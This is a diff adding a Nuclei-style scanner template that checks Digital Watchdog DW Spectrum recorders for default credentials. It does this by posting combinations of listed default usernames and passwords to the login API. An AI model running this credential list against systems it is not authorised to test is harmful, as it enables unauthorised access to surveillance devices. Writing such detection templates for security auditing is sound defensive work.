@@ -1,0 +1,44 @@
+id: digital-watchdog-default-login
+name: Digital Watchdog - Default Login
+author: omranisecurity
+severity: high
+description: Digital Watchdog default login credentials were discovered.
+tags:
+- digital-watchdog
+- default-login
+- dw-spectrum
+- vuln
+- nuclei
+references:
+- https://digitalwatchdog.happyfox.com/kb/article/686-recorder-and-raid-default-login-list/
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /web/rest/v1/login/sessions HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"{{user}}","password":"{{pass}}","setCookie":true}'
+  attack: clusterbomb
+  payloads:
+    user:
+    - admin
+    - dwuser
+    pass:
+    - admin
+    - admin1234
+    - admin12345
+    - Dw5pectrum
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(set_cookie, "x-runtime-guid=")
+    - contains(body, "token\":")
+    - status_code == 200
